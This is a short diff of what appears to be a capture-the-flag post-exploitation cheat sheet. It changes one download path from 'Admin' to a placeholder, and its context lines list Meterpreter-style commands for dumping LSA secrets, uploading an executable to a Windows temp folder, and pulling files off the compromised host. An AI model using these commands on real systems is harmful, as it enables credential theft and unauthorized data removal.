@@ -89,7 +89,7 @@ lsa_dump_secrets                   # LSA secrets (service accounts, etc.)
 ```bash
 pwd / ls / cd <dir>
 upload /local/file.exe C:\\Windows\\Temp\\file.exe
-download C:\\Users\\Admin\\flag.txt /tmp/flag.txt
+download C:\\Users\\<USER>\\flag.txt /tmp/flag.txt
 search -f *.txt -d C:\\Users       # search for files
 ```
 
